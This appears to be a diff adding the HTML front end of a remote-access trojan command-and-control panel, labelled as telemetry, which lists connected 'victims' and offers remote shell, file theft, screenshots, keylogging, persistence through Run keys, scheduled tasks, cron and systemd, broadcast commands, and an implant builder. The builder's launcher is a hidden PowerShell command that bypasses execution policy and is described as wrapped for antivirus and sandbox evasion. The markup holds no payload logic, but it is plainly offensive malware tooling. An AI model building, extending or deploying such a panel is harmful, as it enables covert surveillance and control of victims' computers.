@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>WTA · Command Center</title>
+<link rel="stylesheet" href="/style.css">
+</head>
+<body>
+
+<svg style="display:none" aria-hidden="true">
+  <symbol id="i-grid" viewBox="0 0 24 24"><rect x="3" y="3" width="7" height="7" rx="2"/><rect x="14" y="3" width="7" height="7" rx="2"/><rect x="3" y="14" width="7" height="7" rx="2"/><rect x="14" y="14" width="7" height="7" rx="2"/></symbol>
+  <symbol id="i-users" viewBox="0 0 24 24"><circle cx="9" cy="8" r="3.2"/><path d="M3.5 20a5.5 5.5 0 0 1 11 0"/><path d="M16 5.5a3 3 0 0 1 0 5.5M17 14.5a5 5 0 0 1 3.5 5.5"/></symbol>
+  <symbol id="i-term" viewBox="0 0 24 24"><rect x="2.5" y="4" width="19" height="16" rx="3"/><path d="m6.5 9 3 3-3 3M12.5 15h5"/></symbol>
+  <symbol id="i-file" viewBox="0 0 24 24"><path d="M13 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V9z"/><path d="M13 3v6h6M8.5 13h7M8.5 16.5h7"/></symbol>
+  <symbol id="i-cam" viewBox="0 0 24 24"><rect x="2.5" y="6" width="14" height="12" rx="2.5"/><circle cx="9.5" cy="12" r="3"/><path d="m16.5 11 5-3v8l-5-3z"/></symbol>
+  <symbol id="i-key" viewBox="0 0 24 24"><rect x="2.5" y="6" width="19" height="12" rx="2.5"/><path d="M6 10h1M10 10h1M14 10h1M18 10h1M6 14h1M10 14h1M14 14h1M18 14h1"/></symbol>
+  <symbol id="i-cpu" viewBox="0 0 24 24"><rect x="6" y="6" width="12" height="12" rx="2"/><rect x="10" y="10" width="4" height="4"/><path d="M9 2v4M15 2v4M9 18v4M15 18v4M2 9h4M2 15h4M18 9h4M18 15h4"/></symbol>
+  <symbol id="i-shield" viewBox="0 0 24 24"><path d="M12 2.5 20 6v6c0 4.6-3.1 7.9-8 9.5-4.9-1.6-8-4.9-8-9.5V6z"/><path d="m9 12 2 2 4-4"/></symbol>
+  <symbol id="i-broadcast" viewBox="0 0 24 24"><circle cx="12" cy="12" r="2"/><path d="M7.8 7.8a6 6 0 0 0 0 8.4M16.2 7.8a6 6 0 0 1 0 8.4M4.9 4.9a10 10 0 0 0 0 14.2M19.1 4.9a10 10 0 0 1 0 14.2"/></symbol>
+  <symbol id="i-download" viewBox="0 0 24 24"><path d="M12 3v12M7.5 10.5 12 15l4.5-4.5M4 19h16"/></symbol>
+  <symbol id="i-settings" viewBox="0 0 24 24"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.6 1.6 0 0 0 .3 1.8l.1.1-2 2-.1-.1a1.6 1.6 0 0 0-1.8-.3 1.6 1.6 0 0 0-1 1.5V21h-2.8v-.2a1.6 1.6 0 0 0-1-1.5 1.6 1.6 0 0 0-1.8.3l-.1.1-2-2 .1-.1a1.6 1.6 0 0 0 .3-1.8 1.6 1.6 0 0 0-1.5-1H3v-2.8h.2a1.6 1.6 0 0 0 1.5-1 1.6 1.6 0 0 0-.3-1.8l-.1-.1 2-2 .1.1a1.6 1.6 0 0 0 1.8.3 1.6 1.6 0 0 0 1-1.5V6h2.8v.2a1.6 1.6 0 0 0 1 1.5 1.6 1.6 0 0 0 1.8-.3l.1-.1 2 2-.1.1a1.6 1.6 0 0 0-.3 1.8 1.6 1.6 0 0 0 1.5 1H21v2.8h-.2a1.6 1.6 0 0 0-1.4 1z"/></symbol>
+  <symbol id="i-power" viewBox="0 0 24 24"><path d="M12 3v9M6.5 6.3a8 8 0 1 0 11 0"/></symbol>
+  <symbol id="i-refresh" viewBox="0 0 24 24"><path d="M20 11a8 8 0 1 0-1.5 5M20 5v6h-6"/></symbol>
+  <symbol id="i-search" viewBox="0 0 24 24"><circle cx="10.5" cy="10.5" r="6.5"/><path d="m15.5 15.5 5 5"/></symbol>
+  <symbol id="i-plus" viewBox="0 0 24 24"><path d="M12 5v14M5 12h14"/></symbol>
+  <symbol id="i-check" viewBox="0 0 24 24"><path d="m5 12.5 4.5 4.5L19 7"/></symbol>
+</svg>
+
+<div id="login" class="login-wrap">
+  <div class="login-card">
+    <div class="login-mark"><span>W</span></div>
+    <h1>Telemetry Admin</h1>
+    <p class="muted">Operator command center · v2.1</p>
+    <form id="loginForm">
+      <label for="tokenInput">Access token</label>
+      <input id="tokenInput" type="password" autocomplete="current-password" placeholder="Enter panel token" required>
+      <button class="btn primary wide" type="submit">Authenticate</button>
+    </form>
+    <div id="loginErr" class="login-err"></div>
+  </div>
+</div>
+
+<div id="app" class="app hidden">
+  <aside class="sidebar">
+    <div class="brand"><div class="brand-mark">W</div><div><strong>WTA</strong><span>Command Center</span></div></div>
+    <div class="nav-label">OPERATIONS</div>
+    <nav id="nav">
+      <button class="nav-item active" data-view="sessions"><svg class="ic"><use href="#i-users"/></svg><span>Sessions / Victims</span><b id="navCount" class="pill">0</b></button>
+      <button class="nav-item" data-view="terminal"><svg class="ic"><use href="#i-term"/></svg><span>Terminal</span></button>
+      <button class="nav-item" data-view="files"><svg class="ic"><use href="#i-file"/></svg><span>File Manager</span></button>
+      <button class="nav-item" data-view="screenshot"><svg class="ic"><use href="#i-cam"/></svg><span>Screenshot</span></button>
+      <button class="nav-item" data-view="keylogger"><svg class="ic"><use href="#i-key"/></svg><span>Keylogger</span></button>
+      <button class="nav-item" data-view="processes"><svg class="ic"><use href="#i-cpu"/></svg><span>Processes</span></button>
+      <button class="nav-item" data-view="persistence"><svg class="ic"><use href="#i-shield"/></svg><span>Persistence</span></button>
+      <button class="nav-item" data-view="broadcast"><svg class="ic"><use href="#i-broadcast"/></svg><span>Broadcast</span></button>
+    </nav>
+    <div class="nav-label">SYSTEM</div>
+    <nav>
+      <button class="nav-item" data-view="implants"><svg class="ic"><use href="#i-download"/></svg><span>Implant Builder</span></button>
+      <button class="nav-item" data-view="settings"><svg class="ic"><use href="#i-settings"/></svg><span>Settings</span></button>
+    </nav>
+    <div class="side-foot"><span class="dot ok"></span> C2 online <span id="sideClock"></span></div>
+  </aside>
+
+  <div class="main">
+    <header class="topbar">
+      <div><div class="crumb">WTA / <span id="crumbView">Sessions</span></div><div class="title" id="viewTitle">Sessions / Victims</div></div>
+      <div class="top-right">
+        <div class="stat"><b id="topOnline">0</b><span>online</span></div>
+        <div class="stat"><b id="topTotal">0</b><span>sessions</span></div>
+        <div class="stream-pill"><span class="dot ok pulse"></span> LIVE STREAM</div>
+        <button class="icon-btn" id="logoutBtn" title="Disconnect"><svg class="ic"><use href="#i-power"/></svg></button>
+      </div>
+    </header>
+
+    <div class="content">
+
+      <!-- SESSIONS -->
+      <section class="view active" id="view-sessions">
+        <div class="page-head">
+          <div><h2>Connected victims</h2><p class="muted">Live implants reporting to this command server</p></div>
+          <div class="row gap">
+            <button class="btn" id="refreshBtn"><svg class="ic"><use href="#i-refresh"/></svg> Refresh</button>
+            <button class="btn primary" data-goto="implants"><svg class="ic"><use href="#i-plus"/></svg> Build implant</button>
+          </div>
+        </div>
+        <div class="stats-grid">
+          <div class="card stat-card"><span>ONLINE</span><b id="stOnline" class="green">0</b><small>active sessions</small></div>
+          <div class="card stat-card"><span>OFFLINE</span><b id="stOffline" class="red">0</b><small>last known</small></div>
+          <div class="card stat-card"><span>TOTAL SESSIONS</span><b id="stTotal">0</b><small>ever seen</small></div>
+          <div class="card stat-card"><span>COMMANDS</span><b id="stCommands">0</b><small>dispatched</small></div>
+        </div>
+        <div class="card table-card">
+          <div class="table-tools">
+            <div class="search"><svg class="ic"><use href="#i-search"/></svg><input id="sessionSearch" placeholder="Search hostname, user, IP, OS…"></div>
+            <div class="chips"><button class="chip active" data-filter="all">All</button><button class="chip" data-filter="online">Online</button><button class="chip" data-filter="offline">Offline</button></div>
+          </div>
+          <div class="table-scroll">
+            <table><thead><tr><th>STATUS</th><th>HOSTNAME</th><th>USER</th><th>OS / ARCH</th><th>IP ADDRESS</th><th>PRIVILEGE</th><th>LAST SEEN</th><th>QUEUED</th><th></th></tr></thead>
+              <tbody id="sessionBody"></tbody></table>
+          </div>
+          <div id="emptySessions" class="empty"><svg class="ic big"><use href="#i-users"/></svg><h3>No victims yet</h3><p class="muted">Deploy an implant and it will check in here automatically.</p></div>
+        </div>
+        <div class="card detail-card" id="detailCard">
+          <div class="detail-head"><div><span class="muted">SELECTED VICTIM</span><h3 id="detailHost">—</h3></div><span id="detailStatus" class="badge">none</span></div>
+          <div class="detail-grid" id="detailGrid"></div>
+          <div class="row gap wrap" id="quickActions">
+            <button class="btn primary" data-action="terminal">Open terminal</button>
+            <button class="btn" data-action="screenshot">Capture screen</button>
+            <button class="btn" data-action="files">Browse files</button>
+            <button class="btn" data-action="keylogger">Keylogger</button>
+            <button class="btn danger" data-action="remove">Remove session</button>
+          </div>
+        </div>
+      </section>
+
+      <!-- TERMINAL -->
+      <section class="view" id="view-terminal">
+        <div class="page-head"><div><h2>Terminal</h2><p class="muted">Interactive shell on <span id="termTarget" class="accent">no victim selected</span></p></div><div class="row gap"><button class="btn" id="termClear">Clear</button><button class="btn" id="termQuick">Quick commands</button></div></div>
+        <div class="card terminal-card">
+          <div class="term-bar"><span class="dots"><i></i><i></i><i></i></span><span id="termTitle">wta@local:~$</span></div>
+          <div class="term-body" id="termBody"><div class="term-line muted">Select a victim from Sessions to begin. Type <b>help</b> for available commands.</div></div>
+          <div class="term-input-row"><span id="termPrompt" class="term-prompt">wta@none:~$</span><input id="termInput" autocomplete="off" placeholder="type a command…"><button class="btn primary sm" id="termSend">Run</button></div>
+        </div>
+      </section>
+
+      <!-- FILES -->
+      <section class="view" id="view-files">
+        <div class="page-head"><div><h2>File manager</h2><p class="muted">Target: <span id="fileTarget" class="accent">none</span></p></div></div>
+        <div class="two-col">
+          <div class="card pad"><h4>Remote path</h4><div class="row gap"><input id="filePath" placeholder="C:\Users\Public\notes.txt or /etc/hosts"><button class="btn primary" id="fileList">List / Read</button></div><pre class="out" id="fileOut">output appears here…</pre></div>
+          <div class="card pad"><h4>Upload file</h4><input id="fileUpload" type="file"><div class="row gap mt"><input id="uploadDest" placeholder="destination path on victim"><button class="btn primary" id="fileUploadBtn">Upload</button></div><h4 class="mt">Download file</h4><div class="row gap"><input id="downloadSrc" placeholder="path on victim"><button class="btn" id="fileDownloadBtn">Download</button></div></div>
+        </div>
+      </section>
+
+      <!-- SCREENSHOT -->
+      <section class="view" id="view-screenshot">
+        <div class="page-head"><div><h2>Screenshot</h2><p class="muted">Target: <span id="shotTarget" class="accent">none</span></p></div><button class="btn primary" id="shotBtn"><svg class="ic"><use href="#i-cam"/></svg> Capture now</button></div>
+        <div class="card shot-card"><div id="shotPlaceholder" class="shot-ph"><svg class="ic big"><use href="#i-cam"/></svg><p class="muted">No capture yet — press Capture now</p></div><img id="shotImg" class="hidden" alt="victim screen"><div class="row gap mt" id="shotActions"><a id="shotDownload" class="btn" download="screenshot.png" href="#">Download PNG</a></div></div>
+      </section>
+
+      <!-- KEYLOGGER -->
+      <section class="view" id="view-keylogger">
+        <div class="page-head"><div><h2>Keylogger</h2><p class="muted">Target: <span id="keyTarget" class="accent">none</span></p></div><div class="row gap"><button class="btn primary" id="keyStart">Start</button><button class="btn" id="keyStop">Stop</button><button class="btn" id="keyDump">Dump log</button></div></div>
+        <div class="card pad"><pre class="out tall" id="keyOut">keystroke log appears here…</pre></div>
+      </section>
+
+      <!-- PROCESSES -->
+      <section class="view" id="view-processes">
+        <div class="page-head"><div><h2>Processes</h2><p class="muted">Target: <span id="procTarget" class="accent">none</span></p></div><div class="row gap"><button class="btn primary" id="procRefresh"><svg class="ic"><use href="#i-refresh"/></svg> Refresh</button><input id="killPid" class="short" placeholder="PID"><button class="btn danger" id="procKill">Kill PID</button></div></div>
+        <div class="card pad"><pre class="out tall" id="procOut">process list appears here…</pre></div>
+      </section>
+
+      <!-- PERSISTENCE -->
+      <section class="view" id="view-persistence">
+        <div class="page-head"><div><h2>Persistence</h2><p class="muted">Target: <span id="persistTarget" class="accent">none</span></p></div></div>
+        <div class="card pad"><p class="muted">Installs the agent via HKCU Run key + scheduled task (Windows) or cron + systemd user unit (POSIX). Removal reverses both.</p><div class="row gap mt"><button class="btn primary" id="persistInstall">Install persistence</button><button class="btn danger" id="persistRemove">Remove persistence</button></div><pre class="out mt" id="persistOut">no operation yet…</pre></div>
+      </section>
+
+      <!-- BROADCAST -->
+      <section class="view" id="view-broadcast">
+        <div class="page-head"><div><h2>Broadcast</h2><p class="muted">Dispatch one command to every online victim</p></div></div>
+        <div class="card pad"><div class="row gap"><input id="bcInput" class="grow" placeholder="command, e.g. whoami"><button class="btn primary" id="bcSend"><svg class="ic"><use href="#i-broadcast"/></svg> Broadcast</button></div><div class="row gap mt"><button class="chip" data-bc="whoami">whoami</button><button class="chip" data-bc="ipconfig">ipconfig</button><button class="chip" data-bc="systeminfo">systeminfo</button><button class="chip" data-bc="ping">ping</button></div><pre class="out tall mt" id="bcOut">broadcast log…</pre></div>
+      </section>
+
+      <!-- IMPLANTS -->
+      <section class="view" id="view-implants">
+        <div class="page-head"><div><h2>Implant builder</h2><p class="muted">Bake listener details into the PowerShell telemetry agent</p></div></div>
+        <div class="two-col">
+          <div class="card pad"><h4>Listener parameters</h4><label class="lbl">C2 host / domain</label><input id="impHost" placeholder="c2.example.com"><label class="lbl mt">Port</label><input id="impPort" value="8443" type="number"><label class="lbl mt">Beacon interval (s)</label><input id="impInterval" value="5" type="number"><label class="lbl mt">Jitter (s)</label><input id="impJitter" value="2" type="number"><div class="row gap mt"><button class="btn primary" id="impGenerate"><svg class="ic"><use href="#i-download"/></svg> Generate & download</button><button class="btn" id="impCopy">Copy URL</button></div></div>
+          <div class="card pad"><h4>Ready-to-run launcher</h4><p class="muted">Execute on the target with the built-in AV / sandbox-evasion wrapper:</p><pre class="code mt" id="impLauncher">powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File Invoke-WTA.ps1</pre><p class="muted mt">Also available: POSIX agent <code>implant/linux/implant.py</code> in the repo. Run with <code>python3 implant.py HOST PORT [SESSION_ID]</code>.</p></div>
+        </div>
+      </section>
+
+      <!-- SETTINGS -->
+      <section class="view" id="view-settings">
+        <div class="page-head"><div><h2>Settings</h2><p class="muted">Server state and operator token</p></div></div>
+        <div class="two-col">
+          <div class="card pad"><h4>Server health</h4><pre class="out mt" id="settingsHealth">checking…</pre></div>
+          <div class="card pad"><h4>Change panel token</h4><label class="lbl">New token</label><input id="newToken" type="password" placeholder="new secret"><div class="row gap mt"><button class="btn primary" id="tokenSave">Save token</button><button class="btn" id="tokenClear">Forget locally</button></div><p class="muted mt">Changing the token updates this server process; persist it via the <code>PANEL_TOKEN</code> environment variable on redeploy.</p></div>
+        </div>
+      </section>
+
+    </div>
+  </div>
+</div>
+
+<div id="toasts" class="toasts"></div>
+<script src="/app.js"></script>
+</body>
+</html>
